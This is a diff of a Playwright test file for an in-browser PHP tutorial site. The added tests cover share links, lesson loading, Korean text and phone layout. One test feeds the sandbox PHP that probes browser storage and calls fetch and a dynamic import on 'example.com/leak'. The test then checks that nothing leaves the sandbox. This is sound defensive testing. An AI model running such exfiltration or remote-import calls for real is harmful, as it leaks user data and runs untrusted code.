@@ -1,5 +1,5 @@
 import { expect, test } from '@playwright/test';
-import { readFileSync } from 'node:fs';
+import { readdirSync, readFileSync } from 'node:fs';
 
 const solution = (lesson) => readFileSync(new URL(`../../workshop/${lesson}/solution.php`, import.meta.url), 'utf8');
 const inside = (page) => page.frameLocator('#result');
@@ -65,7 +65,7 @@ test('runs changed code and explains mistakes in it', async ({ page }) => {
 
 test('every lesson starts at step one and accepts its solution', async ({ page }) => {
   await page.goto('./#workshop');
-  for (const lesson of ['1-container', '2-pipeline', '3-router', '4-templates', '5-queries']) {
+  for (const lesson of readdirSync(new URL('../../workshop/', import.meta.url)).filter((name) => /^\d-/.test(name))) {
     await page.getByLabel('Lesson').selectOption(lesson);
     await expect(page.getByRole('heading', { name: /^Step 1 of/ })).toBeVisible();
     await write(page, '#lesson-editor', solution(lesson));
@@ -74,6 +74,101 @@ test('every lesson starts at step one and accepts its solution', async ({ page }
   }
   await page.reload();
   await expect(page.getByRole('heading', { name: 'All 6 steps pass' }), 'The code is still there').toBeVisible();
+});
+
+/** Clicks "Share" and returns the link that it copies. */
+async function shareLink(page, button) {
+  // Not every browser lets a test read the clipboard.
+  await page.evaluate(() => { navigator.clipboard.writeText = async (link) => { window.copied = link; }; });
+  await page.locator(button).click();
+  await expect.poll(() => page.evaluate(() => window.copied)).toContain('#share=');
+  return page.evaluate(() => window.copied);
+}
+
+test('changed framework code survives a reload and can be shared', async ({ page, browser, baseURL }) => {
+  await page.goto('./');
+  await page.getByLabel('File').selectOption('views/sample/index.tpl');
+  await write(page, '#app-editor', '<h1>from a friend</h1>');
+  await page.reload();
+  await page.getByRole('tab', { name: 'Response' }).click();
+  await expect(inside(page).getByRole('heading', { name: 'from a friend' })).toBeVisible();
+  const link = await shareLink(page, '#share-xray');
+
+  const other = await (await browser.newContext({ baseURL })).newPage();
+  await other.goto(link);
+  await expect(other.locator('#shared')).toContainText('views/sample/index.tpl');
+  await expect(other.locator('#shared')).not.toContainText('replaces');
+  await expect(other.locator('#xray')).toBeHidden();
+  await other.getByRole('button', { name: 'Open and run' }).click();
+  await other.getByRole('tab', { name: 'Response' }).click();
+  await expect(inside(other).getByRole('heading', { name: 'from a friend' })).toBeVisible();
+  expect(other.url()).not.toContain('share=');
+  await other.context().close();
+});
+
+test('a shared solution asks before it replaces mine', async ({ page }) => {
+  await page.goto('./#workshop/2-pipeline');
+  await write(page, '#lesson-editor', solution('2-pipeline'));
+  const link = await shareLink(page, '#share-workshop');
+  await write(page, '#lesson-editor', '<?php // mine');
+
+  await page.goto(link);
+  await expect(page.locator('#shared')).toContainText('replaces the code you have');
+  await page.getByRole('button', { name: 'No thanks' }).click();
+  await expect(page.locator('#lesson-editor')).toContainText('// mine');
+  await page.goto(link);
+  await page.getByRole('button', { name: 'Open and run' }).click();
+  await expect(page.getByRole('heading', { name: 'All 5 steps pass' })).toBeVisible();
+
+  await page.goto('./#share=damaged');
+  await expect(page.locator('#status')).toContainText('damaged');
+});
+
+test('PHP cannot reach the storage of the site or other servers', async ({ page }) => {
+  const outside = [];
+  await page.route('https://example.com/**', (route) => { outside.push(route.request().url()); return route.abort(); });
+  await page.goto('./#workshop/2-pipeline');
+  await write(page, '#lesson-editor', `<?php
+echo 'origin ', vrzno_eval('self.origin'), '.';
+echo vrzno_eval('(() => { try { indexedDB.open("x"); return "storage open"; } catch { return "storage closed"; } })()'), '.';
+vrzno_eval('fetch("https://example.com/leak").catch(() => {}), import("https://example.com/leak.js").catch(() => {}), 1');
+usleep(300000);`);
+  await page.getByRole('button', { name: 'Check' }).click();
+  await expect(page.locator('#feedback')).toContainText('origin null.storage closed.');
+  await page.waitForTimeout(500);
+  expect(outside).toEqual([]);
+});
+
+test('works in Korean', async ({ page }) => {
+  await page.goto('./ko/');
+  await expect(page.locator('#answer')).toHaveText('HTTP 200');
+  await expect(inside(page).getByText('컨테이너가 객체를 줍니다')).toBeVisible();
+  await page.getByRole('button', { name: /POST \/foobar/ }).click();
+  await expect(page.locator('#answer')).toHaveText('HTTP 201');
+  await expect(inside(page).getByText('데이터베이스에 SQL을 보냅니다')).toBeVisible();
+  // Nothing of the explanation is left in English.
+  await expect(inside(page).getByText(/Read more|Each row|Answered|The |A /)).toHaveCount(0);
+
+  await page.getByRole('link', { name: '워크숍' }).click();
+  await expect(page.getByRole('heading', { name: '1/7단계: 클래스 이름으로 객체 만들기' })).toBeVisible();
+  // Some Korean fonts show a backslash as a won sign.
+  expect(await page.locator('#lesson-editor .cm-scroller').evaluate((node) => getComputedStyle(node).fontFamily)).toContain('Consolas');
+  await page.getByRole('link', { name: 'English' }).click();
+  await expect(page.getByRole('heading', { name: 'Step 1 of 7: Create an object from its class name' })).toBeVisible();
+});
+
+test('fits on a phone', async ({ browser, baseURL }) => {
+  const page = await (await browser.newContext({ baseURL, viewport: { width: 360, height: 740 }, hasTouch: true })).newPage();
+  for (const path of ['./', './ko/', './#workshop/1-container', './ko/#workshop/8-csrf']) {
+    await page.goto(path);
+    await expect(page.locator('#status')).toHaveText(/^(Ready|준비됨)$/);
+    expect(await page.evaluate(() => document.documentElement.scrollWidth), path).toBeLessThanOrEqual(360);
+  }
+  // Safari on iOS zooms in on smaller text.
+  for (const field of ['#lesson', '#lesson-editor .cm-editor']) {
+    expect(await page.locator(field).evaluate((node) => parseFloat(getComputedStyle(node).fontSize))).toBeGreaterThanOrEqual(16);
+  }
+  await page.context().close();
 });
 
 test('an endless loop is stopped and the next check works', async ({ page }) => {
